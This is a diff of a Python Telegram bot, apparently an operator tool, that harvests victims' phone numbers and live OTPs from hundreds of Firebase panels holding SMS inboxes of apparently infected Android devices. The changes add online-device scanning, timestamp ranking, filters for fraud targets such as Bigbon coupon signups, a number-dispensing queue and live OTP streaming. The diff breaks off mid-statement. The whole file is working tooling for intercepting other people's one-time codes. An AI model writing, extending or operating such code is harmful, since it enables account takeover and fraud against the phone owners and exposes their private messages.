@@ -1,19 +1,27 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-Fresh Number & Real-Time OTP Pro V4 (@sheiin_coupoonBot)
+Fresh Number & Real-Time OTP Pro V5 (@sheiin_coupoonBot)
 ========================================================
-Upgraded with:
-1. Standardized Interactive Telegram UI (inline style buttons, live radar, smooth card edits)
-2. Multi-Root & Multi-Subpath Firebase Discovery (clients/devices/users + url|||key + ?s= base64)
-3. Custom Sender & Message Filter Engine (Exclude OR Match Only, presets, 1-line or guided setup)
-4. Concurrent Batch Prewarmer (<50ms instant number dispensing) + Multi-Stream OTP Watcher
-5. Neon PostgreSQL Persistence + Admin Lock + Render Web Service Health Server
+Upgraded Architecture:
+1. Accurate Online-First Firebase Scanner:
+   - Inspects client trees (clients/devices/users) to find ALL live online devices across 500+ panels.
+   - Tracks locked HTTP 423/401 panels cleanly without spamming logs/errors.
+2. Strict IST Timestamp & Future-Message Guard:
+   - Explicit Asia/Kolkata (+05:30) parsing (identical on Windows & Linux/Render UTC).
+   - Drops future timestamps (> now + 60s) & pinned spam keys (e.g. zzzz_pinned) from ranking.
+   - Ranks strictly newest valid incoming SMS first!
+3. Custom Sender + Message Filter Engine:
+   - Exclude matching numbers (virgin/fresh mode) OR Only Match numbers (targeted mode).
+   - Built-in Bigbon 7-digit BGCity exclude toggle + guided/1-line rule setup.
+4. Clean ReplyKeyboard Dashboard + Live Total Count + Spam-Free UX:
+   - All main controls directly on ReplyKeyboardMarkup.
+   - Shows Total Live Online Numbers, Ready Buffer, Alive/Locked Panels.
+   - Single-message edits & toast confirmations instead of chat spam.
 """
 
 import os
 import re
-import io
 import html
 import json
 import time
@@ -21,7 +29,7 @@ import base64
 import asyncio
 import logging
 import threading
-from datetime import datetime
+from datetime import datetime, timezone, timedelta
 from typing import Any, Dict, List, Optional, Set, Tuple
 
 import aiohttp
@@ -29,7 +37,8 @@ import telebot
 from telebot import types
 from telebot.apihelper import ApiTelegramException
 
-# ─── CONFIG ──────────────────────────────────────────────────────────────────
+# ─── CONFIG & TIMEZONE ───────────────────────────────────────────────────────
+IST = timezone(timedelta(hours=5, minutes=30))
 SCRIPT_DIR = os.path.dirname(os.path.abspath(__file__))
 
 BOT_TOKEN = os.getenv(
@@ -83,19 +92,19 @@ ROOT_KEYS = ["clients", "devices", "users", "Clients", "Devices", "client", "dev
 SMS_SUBPATHS = ["messages", "sms", "inbox", "Sms", "SMS", "callLogs", "calls", "notifications", "receivedSms", "smsList"]
 ONLINE_STATUS_FIELDS = ("status", "online", "isOnline", "connected", "active")
 ONLINE_TRUE_VALUES = {"true", "1", "online", "connected", "active", "yes"}
+FUTURE_SKEW_MS = 60_000.0  # Reject message timestamps > 60s in the future
 
 # ─── GLOBAL STATE ────────────────────────────────────────────────────────────
 STORE: Dict[str, Any] = {
     "panels": [],                  # list of "https://xxx.firebaseio.com/" or "url|||auth_key"
     "bigbon_filter": False,        # built-in 7-digit BGCity/Bigbon exclude toggle
     "custom_filters": [],          # list of {"id","name","sender","msg","mode","is_regex","enabled"}
-    "prewarm_target": 15,          # buffer size for <50ms instant dispense
-    "concurrency": 250,            # async concurrency limit
-    "max_devs_per_panel": 120,     # inspect up to N devices per panel
-    "recency_hours": 72,           # lookback window in hours
-    "online_only": False,          # require <60m online heartbeat if True
+    "prewarm_target": 20,          # ready buffer count
+    "concurrency": 250,            # async semaphore size
+    "recency_hours": 72,           # lookback window in hours for SMS ranking
+    "online_only": True,           # STRICT online devices only
     "multi_stream": True,          # allow concurrent live OTP streams
-    "auto_prewarm": True,          # keep background prewarmer active
+    "auto_prewarm": True,          # keep background prewarmer running
     "last_chat_id": None,
 }
 
@@ -104,11 +113,13 @@ STORE_SAVE_LOCK = threading.Lock()
 LIVE_LOCK = threading.Lock()
 
 USED_NUMBERS: Set[str] = set()
-CLAIMED_POOL: List[Dict[str, Any]] = []   # newest first
-RANKED_DEVICES: List[Dict[str, Any]] = []
+CLAIMED_POOL: List[Dict[str, Any]] = []
+RANKED_DEVICES: List[Dict[str, Any]] = []       # Master sorted online pool (filtered)
+ALL_ONLINE_CACHE: List[Dict[str, Any]] = []     # All inspected online devices for instant re-filter
 PREWARMED_QUEUE: List[Dict[str, Any]] = []
 
-PANEL_SUBPATH_CACHE: Dict[str, str] = {}  # base -> sms_subpath
+PANEL_SUBPATH_CACHE: Dict[str, str] = {}
+LOCKED_PANELS: Set[str] = set()
 TARGET_REGISTRY: Dict[str, Dict[str, Any]] = {}
 TARGET_SEQ = 100
 
@@ -116,21 +127,25 @@ IS_SCANNING = False
 LAST_SCAN_TIME = 0.0
 LAST_SCAN_DURATION = 0.0
 CURRENT_CHAT_ID: Optional[int] = None
-LIVE_MSG_ID: Optional[int] = None
+DASHBOARD_MSG_ID: Optional[int] = None
 LIVE_QUEUE: List[str] = []
 
-ACTIVE_STREAMS: Dict[str, Dict[str, Any]] = {}  # tid -> {"task", "target", "started_at", "hits"}
+ACTIVE_STREAMS: Dict[str, Dict[str, Any]] = {}
 ENGINE_LOOP: Optional[asyncio.AbstractEventLoop] = None
 ENGINE_THREAD: Optional[threading.Thread] = None
 ENGINE_INSTANCE: Optional["FreshEngine"] = None
 
 STATS = {
+    "alive_panels": 0,
+    "locked_panels": 0,
+    "error_panels": 0,
+    "total_online_raw": 0,      # Total online devices across all alive panels
+    "total_live_numbers": 0,    # Online devices with valid unused phone + passing filters
     "dispensed": 0,
     "live_otps": 0,
     "live_sms": 0,
     "filtered_out": 0,
-    "filter_hits": 0,
-    "prewarmed_total": 0,
+    "future_skipped": 0,
     "scans_completed": 0,
 }
 
@@ -172,7 +187,7 @@ def add_to_queue(msg: str):
             LIVE_QUEUE.pop(0)
 
 
-# ─── TELEGRAM SAFE SENDERS ───────────────────────────────────────────────────
+# ─── TELEGRAM SAFE SENDERS (SPAM-FREE) ───────────────────────────────────────
 def safe_send_message(chat_id, text, **kwargs):
     for attempt in range(2):
         try:
@@ -229,7 +244,7 @@ def safe_edit_or_send(chat_id, message_id, text, reply_markup=None, parse_mode="
     return safe_send_message(chat_id, text, parse_mode=parse_mode, reply_markup=reply_markup)
 
 
-# ─── PARSERS & HELPERS ───────────────────────────────────────────────────────
+# ─── PARSERS & IST TIMESTAMP ENGINE ──────────────────────────────────────────
 def clean_phone(val: Any) -> Optional[str]:
     if not val:
         return None
@@ -257,10 +272,68 @@ def extract_otp(text: str) -> Optional[str]:
     return None
 
 
-def format_msg_time(ts_ms: float) -> Tuple[str, str]:
+def _is_future_ts(ts_ms: float, now_ms: Optional[float] = None) -> bool:
     if not ts_ms or ts_ms <= 0:
+        return False
+    ref = now_ms if now_ms is not None else (time.time() * 1000.0)
+    return ts_ms > (ref + FUTURE_SKEW_MS)
+
+
+def get_msg_timestamp_ms(m: dict, mid: str = "", now_ms: Optional[float] = None) -> float:
+    """
+    Strictly extracts IST-consistent epoch milliseconds.
+    - Parses dateTime strings explicitly in Asia/Kolkata (+05:30).
+    - Rejects any future timestamp (> now_ms + 60s) or pinned spam key ('zzzz_pinned').
+    """
+    if mid and str(mid).lower().startswith("zzzz"):
+        return 0.0
+
+    ref_now = now_ms if now_ms is not None else (time.time() * 1000.0)
+    candidates: List[float] = []
+
+    dt_str = str(m.get("dateTime", "") or m.get("datetime", "")).strip()
+    if dt_str:
+        clean_dt = dt_str.replace(" | ", " ").strip().upper()
+        for fmt in ("%d-%m-%Y %I:%M %p", "%d-%m-%Y %I:%M:%S %p", "%d/%m/%Y %I:%M %p", "%Y-%m-%d %H:%M:%S"):
+            try:
+                dt = datetime.strptime(clean_dt, fmt).replace(tzinfo=IST)
+                candidates.append(dt.timestamp() * 1000.0)
+                break
+            except Exception:
+                pass
+
+    for k in ("timestamp", "time", "date"):
+        val = m.get(k)
+        if isinstance(val, (int, float)) and val > 0:
+            candidates.append(float(val * 1000 if val < 10000000000 else val))
+        elif isinstance(val, str) and val.isdigit():
+            iv = int(val)
+            if iv > 1000000000:
+                candidates.append(float(iv * 1000 if iv < 10000000000 else iv))
+
+    if mid and str(mid).isdigit():
+        iv = int(mid)
+        if iv > 1000000000:
+            candidates.append(float(iv * 1000 if iv < 10000000000 else iv))
+
+    # Pick the first valid NON-FUTURE timestamp (prefers IST dateTime string!)
+    saw_future = False
+    for ts in candidates:
+        if _is_future_ts(ts, ref_now):
+            saw_future = True
+            continue
+        if ts > 0:
+            return ts
+
+    if saw_future:
+        STATS["future_skipped"] += 1
+    return 0.0
+
+
+def format_msg_time(ts_ms: float) -> Tuple[str, str]:
+    now_ms = time.time() * 1000.0
+    if not ts_ms or ts_ms <= 0 or _is_future_ts(ts_ms, now_ms):
         return "Unknown", "N/A"
-    now_ms = time.time() * 1000
     diff_sec = max(0.0, (now_ms - ts_ms) / 1000.0)
     if diff_sec < 60:
         rel = f"{int(diff_sec)}s ago"
@@ -270,7 +343,7 @@ def format_msg_time(ts_ms: float) -> Tuple[str, str]:
         rel = f"{diff_sec / 3600.0:.1f}h ago"
     else:
         rel = f"{diff_sec / 86400.0:.1f}d ago"
-    exact = time.strftime("%I:%M:%S %p", time.localtime(ts_ms / 1000.0))
+    exact = datetime.fromtimestamp(ts_ms / 1000.0, tz=IST).strftime("%I:%M:%S %p IST")
     return rel, exact
 
 
@@ -365,6 +438,7 @@ def _add_panels_from_text(raw_text: str) -> Tuple[int, int, int]:
             if base not in existing_bases:
                 STORE["panels"].append(e)
                 existing_bases.add(base)
+                LOCKED_PANELS.discard(base)
                 added += 1
             else:
                 dupes += 1
@@ -384,32 +458,6 @@ def _sync_panels_txt_file():
                 f.write(p + "\n")
     except Exception:
         pass
-
-
-def get_msg_timestamp_ms(m: dict, mid: str) -> float:
-    dt_str = str(m.get("dateTime", "") or m.get("datetime", "")).strip()
-    if dt_str:
-        clean_dt = dt_str.replace(" | ", " ").strip().upper()
-        for fmt in ("%d-%m-%Y %I:%M %p", "%d-%m-%Y %I:%M:%S %p", "%d/%m/%Y %I:%M %p", "%Y-%m-%d %H:%M:%S"):
-            try:
-                dt = datetime.strptime(clean_dt, fmt)
-                return dt.timestamp() * 1000.0
-            except Exception:
-                pass
-
-    for k in ("timestamp", "time", "date"):
-        val = m.get(k)
-        if isinstance(val, (int, float)) and val > 0:
-            return float(val * 1000 if val < 10000000000 else val)
-        if isinstance(val, str) and val.isdigit():
-            iv = int(val)
-            return float(iv * 1000 if iv < 10000000000 else iv)
-
-    if mid and str(mid).isdigit():
-        iv = int(mid)
-        if iv > 1000000000:
-            return float(iv * 1000 if iv < 10000000000 else iv)
-    return 0.0
 
 
 def _is_online(dev: dict) -> bool:
@@ -478,6 +526,39 @@ def extract_phone_from_messages(msgs_data) -> Optional[str]:
     return max(counts, key=counts.__getitem__)
 
 
+def parse_messages_list(msgs_raw, include_future: bool = False) -> List[Tuple[float, str, str, str, dict]]:
+    """
+    Normalizes Firebase messages dict/list into sorted (newest valid IST first) tuples:
+    (ts_ms, mid, sender, body, raw_dict).
+    Excludes future timestamps and pinned spam keys ('zzzz_pinned') by default!
+    """
+    items: List[Tuple[float, str, str, str, dict]] = []
+    if isinstance(msgs_raw, dict):
+        iterable = msgs_raw.items()
+    elif isinstance(msgs_raw, list):
+        iterable = [(str(idx), v) for idx, v in enumerate(msgs_raw) if v is not None]
+    else:
+        return items
+
+    now_ms = time.time() * 1000.0
+    for mid, m in iterable:
+        if not isinstance(m, dict):
+            continue
+        mid_s = str(mid)
+        if not include_future and mid_s.lower().startswith("zzzz"):
+            continue
+        sender = str(m.get("sender") or m.get("from") or m.get("address") or "UNKNOWN").strip()
+        body = str(m.get("message") or m.get("body") or m.get("text") or m.get("content") or "").strip()
+        ts_ms = get_msg_timestamp_ms(m, mid_s, now_ms=now_ms)
+        if not include_future and ts_ms <= 0:
+            # Skip un-dated or future-dated spam messages
+            continue
+        items.append((ts_ms, mid_s, sender, body, m))
+
+    items.sort(key=lambda x: x[0], reverse=True)
+    return items
+
+
 # ─── FILTER ENGINE (SENDER + MESSAGE CUSTOM RULES + BIGBON) ───────────────────
 def message_has_bgcity_7digit_otp(m: dict) -> bool:
     if not isinstance(m, dict):
@@ -495,12 +576,6 @@ def message_has_bgcity_7digit_otp(m: dict) -> bool:
 
 
 def _match_field_pattern(pattern_str: str, value: str, is_regex: bool = False) -> bool:
-    """
-    Matches `value` against `pattern_str`:
-      - empty or '*'/'any'/'all' -> True (wildcard)
-      - 're:<expr>' or is_regex=True -> regex search (re.I)
-      - comma or '|' separated keywords -> True if ANY token matches substring (case-insensitive)
-    """
     pat = (pattern_str or "").strip()
     if not pat or pat.lower() in ("*", "any", "all"):
         return True
@@ -525,40 +600,11 @@ def _match_field_pattern(pattern_str: str, value: str, is_regex: bool = False) -
     return any(tok in t_low for tok in tokens)
 
 
-def parse_messages_list(msgs_raw) -> List[Tuple[float, str, str, str, dict]]:
-    """Normalizes Firebase messages dict/list into sorted (newest-first) tuples: (ts_ms, mid, sender, body, raw_dict)."""
-    items: List[Tuple[float, str, str, str, dict]] = []
-    if isinstance(msgs_raw, dict):
-        iterable = msgs_raw.items()
-    elif isinstance(msgs_raw, list):
-        iterable = [(str(idx), v) for idx, v in enumerate(msgs_raw) if v is not None]
-    else:
-        return items
-
-    for mid, m in iterable:
-        if not isinstance(m, dict):
-            continue
-        sender = str(m.get("sender") or m.get("from") or m.get("address") or "UNKNOWN").strip()
-        body = str(m.get("message") or m.get("body") or m.get("text") or m.get("content") or "").strip()
-        ts_ms = get_msg_timestamp_ms(m, str(mid))
-        items.append((ts_ms, str(mid), sender, body, m))
-
-    items.sort(key=lambda x: x[0], reverse=True)
-    return items
-
-
 def evaluate_device_filters(
     parsed_msgs: List[Tuple[float, str, str, str, dict]],
     bigbon_active: Optional[bool] = None,
     custom_filters: Optional[List[dict]] = None
 ) -> Tuple[bool, str]:
-    """
-    Returns (passed: bool, reason: str).
-    - bigbon_active: excludes numbers having 7-digit BGCity/Bigbon OTP.
-    - custom_filters:
-        - mode == 'exclude': REJECTS device if ANY message matches both rule.sender and rule.msg.
-        - mode == 'only': REJECTS device if NO message matches both rule.sender and rule.msg.
-    """
     if bigbon_active is None:
         bigbon_active = bool(STORE.get("bigbon_filter", False))
     if custom_filters is None:
@@ -570,7 +616,7 @@ def evaluate_device_filters(
     if bigbon_active:
         for _, _, _, _, m in parsed_msgs:
             if message_has_bgcity_7digit_otp(m):
-                return False, "Bigbon 7D BGCity Exclude"
+                return False, "Bigbon 7D Exclude"
 
     for rule in custom_filters:
         r_sender = rule.get("sender", "*")
@@ -599,13 +645,39 @@ def get_active_filters_summary() -> str:
         active_rules = [r for r in STORE.get("custom_filters", []) if r.get("enabled", True)]
     parts = []
     if bb_on:
-        parts.append("🎯 Bigbon 7D Exclude")
+        parts.append("🎯 Bigbon 7D")
     for r in active_rules[:3]:
         icon = "🚫" if r.get("mode", "exclude") == "exclude" else "✅"
         parts.append(f"{icon} {html.escape(r.get('name', 'Rule'))}")
     if len(active_rules) > 3:
         parts.append(f"+{len(active_rules) - 3} more")
-    return ", ".join(parts) if parts else "None (All Pass)"
+    return ", ".join(parts) if parts else "None (All Online Pass)"
+
+
+def rebuild_filtered_pools_from_cache():
+    """Instant in-memory re-filter & re-rank by newest valid IST SMS timestamp."""
+    with DATA_LOCK:
+        cached = list(ALL_ONLINE_CACHE)
+        used = set(USED_NUMBERS)
+        new_ranked: List[Dict[str, Any]] = []
+        filtered_cnt = 0
+
+        for item in cached:
+            phone = item.get("phone")
+            if not phone or phone in used:
+                continue
+            parsed_msgs = item.get("parsed_msgs", [])
+            ok, _ = evaluate_device_filters(parsed_msgs)
+            if not ok:
+                filtered_cnt += 1
+                continue
+            new_ranked.append(item)
+
+        new_ranked.sort(key=lambda x: x.get("last_msg_ts", 0.0), reverse=True)
+        RANKED_DEVICES[:] = new_ranked
+        PREWARMED_QUEUE[:] = new_ranked[:max(5, int(STORE.get("prewarm_target", 20)))]
+        STATS["filtered_out"] = filtered_cnt
+        STATS["total_live_numbers"] = len(new_ranked)
 
 
 # ─── NEON POSTGRESQL + LOCAL PERSISTENCE ─────────────────────────────────────
@@ -649,7 +721,7 @@ def init_db():
                 );
             """)
         conn.commit()
-        logger.info("✅ Neon PostgreSQL tables verified for Fresh Number & OTP Pro.")
+        logger.info("✅ Neon PostgreSQL tables verified for Fresh Number & OTP Pro V5.")
     except Exception as e:
         logger.error(f"Database init error: {e}")
     finally:
@@ -667,17 +739,6 @@ def _import_legacy_local_files():
                     changed = True
             except Exception:
                 pass
-
-        if not STORE.get("bigbon_filter") and os.path.exists(BIGBON_STATE_FILE):
-            try:
-                with open(BIGBON_STATE_FILE, "r", encoding="utf-8") as f:
-                    bdata = json.load(f)
-                    if bdata.get("bigbon_filter_active"):
-                        STORE["bigbon_filter"] = True
-                        changed = True
-            except Exception:
-                pass
-
         if os.path.exists(USED_NUMBERS_FILE):
             try:
                 with open(USED_NUMBERS_FILE, "r", encoding="utf-8") as f:
@@ -687,7 +748,8 @@ def _import_legacy_local_files():
                             USED_NUMBERS.add(p)
             except Exception:
                 pass
-
+        # Enforce strict online_only default
+        STORE["online_only"] = True
     if changed:
         save_store()
 
@@ -712,9 +774,8 @@ def load_store():
                     loaded_from_db = True
 
                 cur.execute("SELECT phone FROM fresh_used_numbers;")
-                used_rows = cur.fetchall()
                 with DATA_LOCK:
-                    for ur in used_rows:
+                    for ur in cur.fetchall():
                         if ur[0]:
                             USED_NUMBERS.add(ur[0])
 
@@ -734,18 +795,17 @@ def load_store():
                             "panel": r[2] or "",
                             "claimed_at": float(r[6] or time.time()),
                             "vitality": {
-                                "badge": r[3] or "🟢 Active",
+                                "badge": r[3] or "🟢 Online",
                                 "battery": r[4] or "N/A",
-                                "model": r[5] or "Unknown Android",
+                                "model": r[5] or "Android",
                                 "online": True,
-                                "last_ts": 0,
+                                "last_ts": 0.0,
                                 "msg_count": 0,
                             },
                         })
             logger.info(
                 f"✅ Loaded Fresh OTP DB: {len(STORE['panels'])} panels, "
-                f"{len(STORE['custom_filters'])} custom filters, "
-                f"{len(CLAIMED_POOL)} claimed, {len(USED_NUMBERS)} used."
+                f"{len(STORE['custom_filters'])} filters, {len(CLAIMED_POOL)} claimed, {len(USED_NUMBERS)} used."
             )
         except Exception as e:
             logger.error(f"Error loading DB: {e}")
@@ -812,22 +872,16 @@ def persist_used_number(phone: str):
         USED_NUMBERS.add(phone)
     if already:
         return
-
     try:
         with open(USED_NUMBERS_FILE, "a", encoding="utf-8") as f:
             f.write(f"{phone}\n")
     except Exception:
         pass
-
     conn = get_db_connection()
     if conn:
         try:
             with conn.cursor() as cur:
-                cur.execute("""
-                    INSERT INTO fresh_used_numbers (phone)
-                    VALUES (%s)
-                    ON CONFLICT (phone) DO NOTHING;
-                """, [phone])
+                cur.execute("INSERT INTO fresh_used_numbers (phone) VALUES (%s) ON CONFLICT (phone) DO NOTHING;", [phone])
             conn.commit()
         except Exception:
             pass
@@ -855,25 +909,17 @@ def persist_claimed_entry(entry: Dict[str, Any]):
                     INSERT INTO fresh_claimed_pool (phone, cid, panel, badge, battery, model, claimed_at, updated_at)
                     VALUES (%s, %s, %s, %s, %s, %s, %s, CURRENT_TIMESTAMP)
                     ON CONFLICT (phone) DO UPDATE SET
-                        cid = EXCLUDED.cid,
-                        panel = EXCLUDED.panel,
-                        badge = EXCLUDED.badge,
-                        battery = EXCLUDED.battery,
-                        model = EXCLUDED.model,
-                        claimed_at = EXCLUDED.claimed_at,
-                        updated_at = CURRENT_TIMESTAMP;
+                        cid = EXCLUDED.cid, panel = EXCLUDED.panel, badge = EXCLUDED.badge,
+                        battery = EXCLUDED.battery, model = EXCLUDED.model,
+                        claimed_at = EXCLUDED.claimed_at, updated_at = CURRENT_TIMESTAMP;
                 """, [
-                    phone,
-                    str(entry.get("cid", "")),
-                    str(entry.get("panel", "")),
-                    str(v.get("badge", "🟢 Active")),
-                    str(v.get("battery", "N/A")),
-                    str(v.get("model", "Unknown Android")),
-                    float(entry.get("claimed_at", time.time())),
+                    phone, str(entry.get("cid", "")), str(entry.get("panel", "")),
+                    str(v.get("badge", "🟢 Online")), str(v.get("battery", "N/A")),
+                    str(v.get("model", "Android")), float(entry.get("claimed_at", time.time())),
                 ])
             conn.commit()
-        except Exception as e:
-            logger.debug(f"DB claimed save error: {e}")
+        except Exception:
+            pass
         finally:
             conn.close()
     save_store()
@@ -904,14 +950,16 @@ def register_target(target: Dict[str, Any]) -> str:
     with DATA_LOCK:
         TARGET_SEQ += 1
         tid = f"r{TARGET_SEQ}"
-        TARGET_REGISTRY[tid] = target
-        if len(TARGET_REGISTRY) > 1500:
-            for k in list(TARGET_REGISTRY.keys())[:500]:
+        # Store lightweight copy without huge parsed_msgs list
+        light = {k: v for k, v in target.items() if k != "parsed_msgs"}
+        TARGET_REGISTRY[tid] = light
+        if len(TARGET_REGISTRY) > 2000:
+            for k in list(TARGET_REGISTRY.keys())[:700]:
                 TARGET_REGISTRY.pop(k, None)
     return tid
 
 
-# ─── ASYNC FIREBASE & PREWARMER ENGINE ───────────────────────────────────────
+# ─── ASYNC ONLINE-FIRST FIREBASE ENGINE ──────────────────────────────────────
 class FreshEngine:
     def __init__(self):
         self.session: Optional[aiohttp.ClientSession] = None
@@ -919,10 +967,10 @@ class FreshEngine:
     async def get_session(self) -> aiohttp.ClientSession:
         if self.session is None or self.session.closed:
             connector = aiohttp.TCPConnector(limit=500, limit_per_host=40, enable_cleanup_closed=True, ssl=False)
-            self.session = aiohttp.ClientSession(connector=connector, timeout=aiohttp.ClientTimeout(total=5.0))
+            self.session = aiohttp.ClientSession(connector=connector, timeout=aiohttp.ClientTimeout(total=6.0))
         return self.session
 
-    async def _fb_get_json(self, url: str, timeout_sec: float = 3.0) -> Tuple[int, Any]:
+    async def _fb_get_json(self, url: str, timeout_sec: float = 4.0) -> Tuple[int, Any]:
         s = await self.get_session()
         try:
             async with s.get(url, timeout=timeout_sec) as r:
@@ -935,15 +983,9 @@ class FreshEngine:
     async def _detect_sms_subpath_and_messages(
         self, base: str, key: str, cid: str, hint: Optional[str] = None
     ) -> Tuple[str, Any]:
-        subpaths = [hint] + [sp for sp in SMS_SUBPATHS if sp != hint] if hint else list(SMS_SUBPATHS)
-        # Fast path: check top 3 subpaths first, fallback to remaining
-        for sp in subpaths[:3]:
-            st, data = await self._fb_get_json(_fb_url(base, f"{sp}/{cid}.json", key), 3.0)
-            if st == 200 and isinstance(data, (dict, list)) and data:
-                PANEL_SUBPATH_CACHE[base] = sp
-                return sp, data
-        for sp in subpaths[3:]:
-            st, data = await self._fb_get_json(_fb_url(base, f"{sp}/{cid}.json", key), 2.5)
+        subpaths = [hint] + [sp for sp in SMS_SUBPATHS if sp != hint] if hint else ["messages", "sms", "inbox"]
+        for sp in subpaths[:4]:
+            st, data = await self._fb_get_json(_fb_url(base, f"{sp}/{cid}.json", key), 3.5)
             if st == 200 and isinstance(data, (dict, list)) and data:
                 PANEL_SUBPATH_CACHE[base] = sp
                 return sp, data
@@ -952,7 +994,7 @@ class FreshEngine:
     async def _fetch_client_record(self, base: str, key: str, cid: str, root_hint: Optional[str] = None) -> Optional[dict]:
         roots = [root_hint] + [rk for rk in ROOT_KEYS[:3] if rk != root_hint] if root_hint else ROOT_KEYS[:3]
         for rk in roots:
-            st, cdata = await self._fb_get_json(_fb_url(base, f"{rk}/{cid}.json", key), 2.2)
+            st, cdata = await self._fb_get_json(_fb_url(base, f"{rk}/{cid}.json", key), 2.5)
             if st == 200 and isinstance(cdata, dict) and cdata:
                 return cdata
         return None
@@ -961,40 +1003,32 @@ class FreshEngine:
         last_ts = parsed_msgs[0][0] if parsed_msgs else 0.0
         msg_count = len(parsed_msgs)
         battery = "N/A"
-        model = "Unknown Android"
+        model = "Android"
         client_online = False
 
         if isinstance(cdata, dict):
             b_lvl = cdata.get("battery") or cdata.get("batteryLevel") or cdata.get("batteryPercentage")
             if b_lvl is not None:
-                battery = f"{b_lvl}%"
+                battery = str(b_lvl) if "%" in str(b_lvl) else f"{b_lvl}%"
             m_name = cdata.get("model") or cdata.get("deviceModel") or cdata.get("manufacturer") or cdata.get("deviceName")
             if m_name:
-                model = str(m_name).strip()[:35]
+                model = str(m_name).strip()[:32]
             client_online = _is_online(cdata)
 
-        online = False
-        badge = "🔴 Stale"
         if last_ts > 0:
+            rel_str, _ = format_msg_time(last_ts)
             diff_sec = max(0.0, (time.time() * 1000.0 - last_ts) / 1000.0)
-            if diff_sec <= 300:
-                online = True
-                badge = f"🟢 Online (SMS {int(diff_sec)}s ago)"
-            elif diff_sec <= 3600:
-                online = True
-                badge = f"🟡 Active ({int(diff_sec / 60)}m ago)"
-            elif diff_sec <= 86400:
-                online = client_online
-                badge = f"🟠 {'Online / ' if client_online else ''}Idle ({int(diff_sec / 3600)}h ago)"
+            if client_online:
+                badge = f"🟢 Online (SMS {rel_str})"
+            elif diff_sec <= 600:
+                badge = f"🟡 Recent ({rel_str})"
             else:
-                online = client_online
-                badge = "🟢 Online (Client)" if client_online else "🔴 Stale (>24h)"
-        elif client_online:
-            online = True
-            badge = "🟢 Online (Client)"
+                badge = f"🔴 Offline ({rel_str})"
+        else:
+            badge = "🟢 Online (No Valid SMS)" if client_online else "🔴 Offline"
 
         return {
-            "online": online,
+            "online": client_online,
             "badge": badge,
             "last_ts": last_ts,
             "battery": battery,
@@ -1002,65 +1036,13 @@ class FreshEngine:
             "msg_count": msg_count,
         }
 
-    async def inspect_candidate_device(self, dev: Dict[str, Any], enforce_filters: bool = True) -> Tuple[Optional[Dict[str, Any]], str]:
-        """Single fast concurrent pass fetching messages + client metadata together."""
-        panel_entry = dev["panel_entry"]
-        base, key = _parse_panel_entry(panel_entry)
-        cid = dev["cid"]
-        sp_hint = dev.get("sms_subpath") or PANEL_SUBPATH_CACHE.get(base)
-        rk_hint = dev.get("root_key")
-
-        msgs_task = self._detect_sms_subpath_and_messages(base, key, cid, hint=sp_hint)
-        client_task = self._fetch_client_record(base, key, cid, root_hint=rk_hint)
-        (used_sp, msgs_raw), cdata = await asyncio.gather(msgs_task, client_task)
-
-        parsed_msgs = parse_messages_list(msgs_raw) if msgs_raw else []
-
-        # Resolve genuine 10-digit Indian phone
-        phone = dev.get("phone")
-        if not phone and isinstance(cdata, dict):
-            phone = extract_phone_from_client_dict(cdata)
-        if not phone and msgs_raw:
-            phone = extract_phone_from_messages(msgs_raw)
-
-        if not phone or len(phone) != 10 or phone[0] not in "6789":
-            return None, "No Phone"
-
-        with DATA_LOCK:
-            if phone in USED_NUMBERS:
-                return None, "Used"
-
-        vitality = self._build_vitality(parsed_msgs, cdata)
-        if STORE.get("online_only", False) and not vitality["online"]:
-            return None, "Offline"
-
-        if enforce_filters:
-            passed, reason = evaluate_device_filters(parsed_msgs)
-            if not passed:
-                STATS["filtered_out"] += 1
-                return None, reason
-            STATS["filter_hits"] += 1
-
-        enriched = {
-            "panel": base,
-            "panel_entry": panel_entry,
-            "cid": cid,
-            "phone": phone,
-            "sms_subpath": used_sp,
-            "root_key": rk_hint or "clients",
-            "last_msg_ts": vitality["last_ts"] or dev.get("last_msg_ts", 0),
-            "sms_count": vitality["msg_count"] or dev.get("sms_count", 0),
-            "vitality": vitality,
-        }
-        return enriched, "OK"
-
     async def check_device_vitality(self, panel_entry: str, cid: str, sp_hint: Optional[str] = None) -> Dict[str, Any]:
         base, key = _parse_panel_entry(panel_entry)
         (_, msgs_raw), cdata = await asyncio.gather(
             self._detect_sms_subpath_and_messages(base, key, cid, hint=sp_hint or PANEL_SUBPATH_CACHE.get(base)),
             self._fetch_client_record(base, key, cid)
         )
-        parsed = parse_messages_list(msgs_raw) if msgs_raw else []
+        parsed = parse_messages_list(msgs_raw, include_future=False) if msgs_raw else []
         return self._build_vitality(parsed, cdata)
 
     async def fetch_latest_5_messages(self, panel_entry: str, cid: str, phone: str, sp_hint: Optional[str] = None) -> str:
@@ -1069,9 +1051,9 @@ class FreshEngine:
         if not msgs_raw:
             return f"📭 Inbox is empty on device <code>{html.escape(cid)}</code>."
 
-        parsed = parse_messages_list(msgs_raw)
+        parsed = parse_messages_list(msgs_raw, include_future=False)
         if not parsed:
-            return f"📭 Inbox is empty on device <code>{html.escape(cid)}</code>."
+            return f"📭 Koi valid current/past SMS nahi mila (future/pinned skipped) on <code>{html.escape(cid)}</code>."
 
         top5 = parsed[:5]
         latest_ts = top5[0][0]
@@ -1080,167 +1062,164 @@ class FreshEngine:
         out = [
             f"📩 <b>LATEST SMS FOR</b> <code>{html.escape(phone)}</code>",
             "━━━━━━━━━━━━━━━━━━━━━━",
-            f"🕒 <b>LATEST ARRIVED:</b> <code>{exact_time} ({rel_time})</code>",
+            f"🕒 <b>LATEST VALID SMS (IST):</b> <code>{exact_time} ({rel_time})</code>",
             f"📂 <b>Subpath:</b> <code>/{html.escape(sp)}</code>",
             "━━━━━━━━━━━━━━━━━━━━━━\n",
         ]
-        for i, (ts_val, _, sender, body, m) in enumerate(top5, 1):
-            dtime = str(m.get("dateTime") or "")
-            if not dtime and ts_val > 0:
-                dtime = time.strftime("%d-%b %I:%M %p", time.localtime(ts_val / 1000.0))
+        for i, (ts_val, _, sender, body, _) in enumerate(top5, 1):
+            dtime = datetime.fromtimestamp(ts_val / 1000.0, tz=IST).strftime("%d-%b %I:%M:%S %p") if ts_val > 0 else "N/A"
             otp = extract_otp(body)
-            otp_line = f"\n🔑 <b>Extracted OTP:</b> <code>{html.escape(otp)}</code>" if otp else ""
+            otp_line = f"\n🔑 <b>OTP:</b> <code>{html.escape(otp)}</code>" if otp else ""
             out.append(
-                f"<b>{i}. [{html.escape(sender)}]</b> <i>({html.escape(dtime)})</i>\n"
